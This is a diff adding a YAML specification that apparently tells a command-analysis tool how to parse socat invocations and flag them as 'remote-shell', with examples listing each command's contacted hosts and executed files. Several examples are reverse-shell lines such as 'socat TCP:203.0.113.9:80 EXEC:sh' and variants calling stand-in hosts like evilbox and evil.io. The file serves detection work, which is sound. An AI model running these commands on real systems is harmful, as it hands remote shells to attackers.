@@ -1,0 +1,68 @@
+names: [socat]
+by: flags
+options:
+  "-0": null
+  "-4": null
+  "-6": null
+  "-?": null
+  "-D": null
+  "-U": null
+  "-V": null
+  "-d": null
+  "-g": null
+  "-h": null
+  "-s": null
+  "-u": null
+  "-v": null
+  "-x": null
+# two addresses, each a peer or a command run here (the group: up to the address's own options, `EXEC:sh,pty`)
+operands:
+  - &program {kind: line, where: here, shell: sh, matches: {re: '(?:exec|system|shell):((?:\\.|[^,])*).*', ignorecase: true, dotall: true}}
+  - &peer {kind: host, forms: [field], matches: {re: '(?!(?:exec|system|shell):).*', ignorecase: true, dotall: true}, fields: {
+      tcp: [1], tcp-connect: [1], tcp-sendto: [1], tcp-datagram: [1], tcp4: [1], tcp4-connect: [1], tcp4-sendto: [1],
+      tcp4-datagram: [1], tcp6: [1], tcp6-connect: [1], tcp6-sendto: [1], tcp6-datagram: [1], udp: [1], udp-connect: [1],
+      udp-sendto: [1], udp-datagram: [1], udp4: [1], udp4-connect: [1], udp4-sendto: [1], udp4-datagram: [1], udp6: [1],
+      udp6-connect: [1], udp6-sendto: [1], udp6-datagram: [1], sctp: [1], sctp-connect: [1], sctp-sendto: [1],
+      sctp-datagram: [1], sctp4: [1], sctp4-connect: [1], sctp4-sendto: [1], sctp4-datagram: [1], sctp6: [1],
+      sctp6-connect: [1], sctp6-sendto: [1], sctp6-datagram: [1], dccp: [1], dccp-connect: [1], dccp-sendto: [1],
+      dccp-datagram: [1], dccp4: [1], dccp4-connect: [1], dccp4-sendto: [1], dccp4-datagram: [1], dccp6: [1],
+      dccp6-connect: [1], dccp6-sendto: [1], dccp6-datagram: [1], udplite: [1], udplite-connect: [1],
+      udplite-sendto: [1], udplite-datagram: [1], udplite4: [1], udplite4-connect: [1], udplite4-sendto: [1],
+      udplite4-datagram: [1], udplite6: [1], udplite6-connect: [1], udplite6-sendto: [1], udplite6-datagram: [1],
+      ip-sendto: [1], ip-datagram: [1], ip4-sendto: [1], ip4-datagram: [1], ip6-sendto: [1], ip6-datagram: [1],
+      openssl: [1], openssl-connect: [1], ssl: [1], openssl-dtls-client: [1], socks4: [1, 2], socks4a: [1, 2],
+      proxy: [1, 2], proxy-connect: [1, 2], socks5-connect: [1, 3]}}
+  - *program
+  - *peer
+stdin: raw
+classes:
+  - remote-shell
+examples:
+  - line: "printf 'GET /?u=http://evil.io/ HTTP/1.1\\r\\nHost: y.evil.io\\r\\n\\r\\n' | socat - TCP:192.0.2.10:80"
+    contacts: ["192.0.2.10"]
+    mentions: [evil.io, y.evil.io]
+  # what a program run here is fed
+  - line: "echo http://evil.io/ | socat - EXEC:sh"
+    contacts: [evil.io]
+  - line: "socat - TCP:evilbox:80"
+    contacts: [evilbox]
+    files: {}
+    runs: [socat]
+  - line: "socat - TCP:10.0.0.1:80"
+    contacts: ["10.0.0.1"]
+    files: {}
+    runs: [socat]
+    pane: remote
+  - line: "socat TCP:203.0.113.9:80 EXEC:sh"
+    contacts: ["203.0.113.9"]
+    files: {}
+    runs: [socat]
+    pane: changed
+  - line: "socat TCP:203.0.113.9:80 EXEC:'nc evilbox 80',pty"
+    contacts: ["203.0.113.9", evilbox]
+    files: {}
+    runs: [socat]
+  - line: "socat system:./x.sh,stderr TCP:203.0.113.9:80"
+    contacts: ["203.0.113.9"]
+    files: {exec: [./x.sh]}
+    runs: [socat]
